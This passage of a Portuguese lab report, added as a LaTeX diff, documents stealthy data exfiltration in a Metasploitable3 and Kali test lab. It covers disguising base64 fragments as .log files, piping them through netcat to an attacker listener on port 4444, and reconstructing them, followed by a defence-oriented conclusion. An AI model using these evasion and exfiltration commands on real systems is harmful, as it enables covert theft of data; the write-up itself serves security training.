+ls -la fragmento_*
+\end{verbatim}
+
+\subsubsection{Resultado Obtido}
+
+O conteúdo foi dividido em múltiplos arquivos menores.
+
+\subsubsection{Análise}
+
+A fragmentação dificulta a identificação de grandes volumes de dados sendo transferidos simultaneamente.
+
+\subsection{Técnica 3 - Disfarce de Arquivos}
+
+\subsubsection{Objetivo}
+
+Ocultar a verdadeira finalidade dos arquivos gerados.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item Bash
+\item MV
+\end{itemize}
+
+\subsubsection{Comandos Executados}
+
+\begin{verbatim}
+mv fragmento_aa update.log
+mv fragmento_ab cache.log
+mv fragmento_ac system.log
+\end{verbatim}
+
+\subsubsection{Validação}
+
+\begin{verbatim}
+ls -la *.log
+\end{verbatim}
+
+\subsubsection{Resultado Obtido}
+
+Os fragmentos passaram a possuir nomes semelhantes a arquivos legítimos do sistema.
+
+\subsubsection{Análise}
+
+A técnica reduz a probabilidade de identificação imediata durante inspeções manuais.
+
+\subsection{Técnica 4 - Exfiltração Utilizando Netcat}
+
+\subsubsection{Objetivo}
+
+Transmitir os dados utilizando um canal alternativo simples.
+
+\subsubsection{Ferramentas Utilizadas}
+
+\begin{itemize}
+\item Netcat
+\end{itemize}
+
+\subsubsection{Preparação do Receptor}
+
+Na máquina Kali:
+
+\begin{verbatim}
+nc -lvnp 4444 > dados_recebidos.log
+\end{verbatim}
+
+\subsubsection{Transmissão}
+
+No Ubuntu:
+
+\begin{verbatim}
+cat update.log cache.log system.log \
+| nc 192.168.24.6 4444
+\end{verbatim}
+
+\subsubsection{Resultado Obtido}
+
+Os fragmentos foram transmitidos com sucesso para a máquina receptora.
+
+\subsubsection{Validação}
+
+Na máquina Kali:
+
+\begin{verbatim}
+cat dados_recebidos.log
+\end{verbatim}
+
+Foi possível observar o conteúdo codificado recebido.
+
+\subsection{Reconstrução dos Dados}
+
+Após o recebimento dos fragmentos, os dados foram reconstruídos.
+
+\subsubsection{Comando Executado}
+
+\begin{verbatim}
+cat dados_recebidos.log | base64 -d
+\end{verbatim}
+
+\subsubsection{Resultado Obtido}
+
+\begin{verbatim}
+Dados confidenciais do laboratório
+\end{verbatim}
+
+O conteúdo original foi recuperado integralmente.
+
+\subsection{Fluxo Completo da Exfiltração}
+
+\begin{verbatim}
+Arquivo Original
+        |
+        v
++--------------------+
+| Codificação Base64 |
++--------------------+
+        |
+        v
++--------------------+
+| Fragmentação       |
++--------------------+
+        |
+        v
++--------------------+
+| Disfarce (.log)    |
++--------------------+
+        |
+        v
++--------------------+
+| Netcat             |
++--------------------+
+        |
+        v
++--------------------+
+| Kali Linux         |
++--------------------+
+        |
+        v
+Reconstrução
+\end{verbatim}
+
+\subsection{Tabela Consolidada das Técnicas Utilizadas}
+
+\begin{table}[H]
+\centering
+\caption{Técnicas de Camuflagem e Exfiltração}
+\label{tab:camuflagem}
+\begin{tabular}{|p{4cm}|p{5cm}|p{5cm}|}
+\hline
+\textbf{Técnica} &
+\textbf{Objetivo} &
+\textbf{Resultado} \\ \hline
+
+Base64 &
+Camuflar conteúdo &
+Dados não ficaram legíveis diretamente. \\ \hline
+
+Fragmentação &
+Dividir informações &
+Múltiplos arquivos menores foram gerados. \\ \hline
+
+Disfarce de Arquivos &
+Ocultar finalidade &
+Arquivos passaram a possuir aparência legítima. \\ \hline
+
+Netcat &
+Canal alternativo &
+Transferência realizada com sucesso. \\ \hline
+
+Reconstrução &
+Recuperação dos dados &
+Conteúdo original restaurado integralmente. \\ \hline
+
+\end{tabular}
+\end{table}
+
+\subsection{Resumo Técnico da Exfiltração}
+
+\begin{table}[H]
+\centering
+\caption{Resumo do Processo de Exfiltração}
+\label{tab:resumo_exfil}
+\begin{tabular}{|p{5cm}|p{8cm}|}
+\hline
+\textbf{Item} &
+\textbf{Descrição} \\ \hline
+
+Origem &
+Ubuntu Pivot (192.168.24.7) \\ \hline
+
+Destino &
+Kali Linux (192.168.24.6) \\ \hline
+
+Canal Utilizado &
+Netcat TCP \\ \hline
+
+Método de Camuflagem &
+Base64 + Fragmentação + Disfarce de Arquivos \\ \hline
+
+Tipo de Arquivo &
+Arquivo de teste do laboratório \\ \hline
+
+Resultado &
+Transferência e reconstrução bem-sucedidas \\ \hline
+
+\end{tabular}
+\end{table}
+
+\section*{Conclusão}
+
+A execução das atividades propostas permitiu demonstrar, de forma integrada, diversas etapas que compõem uma operação ofensiva após a obtenção do acesso inicial a um ambiente comprometido. Utilizando o servidor Metasploitable3 Ubuntu como ponto de apoio, foi possível reproduzir técnicas amplamente utilizadas em cenários reais de pós-exploração, evidenciando os desafios enfrentados pelas equipes de defesa na detecção e contenção de ameaças avançadas.
+
+Na primeira etapa, a movimentação lateral possibilitou a expansão do comprometimento para outros ativos da infraestrutura por meio da identificação de serviços expostos, execução remota de comandos e transferência de arquivos entre sistemas. Em seguida, a criação de canais ocultos de comunicação demonstrou como túneis, proxies e conexões encadeadas podem ser utilizados para contornar segmentações de rede e acessar recursos internos de forma indireta.
+
+A terceira etapa evidenciou a importância das técnicas de evasão e ofuscação, mostrando como comandos, processos e artefatos podem ser ocultados para dificultar análises forenses e mecanismos tradicionais de monitoramento. Por fim, a simulação de exfiltração furtiva de dados demonstrou como informações podem ser camufladas, fragmentadas e transmitidas por canais alternativos, reduzindo a probabilidade de detecção durante a transferência.
+
+Os resultados obtidos evidenciam que a combinação dessas técnicas aumenta significativamente a capacidade de um invasor de manter acesso ao ambiente comprometido, movimentar-se lateralmente, estabelecer comunicações persistentes e extrair informações sensíveis. Consequentemente, torna-se fundamental que organizações adotem estratégias de defesa em profundidade, incluindo segmentação adequada de redes, monitoramento contínuo de tráfego, análise comportamental de processos, controle de privilégios e mecanismos avançados de detecção e resposta a incidentes.
+
+Conclui-se que o laboratório atingiu os objetivos propostos, proporcionando uma visão prática das fases de pós-exploração em operações ofensivas e reforçando a importância da compreensão dessas técnicas para o desenvolvimento de estratégias eficazes de proteção, monitoramento e resposta a ameaças cibernéticas.
+
+\end{document}
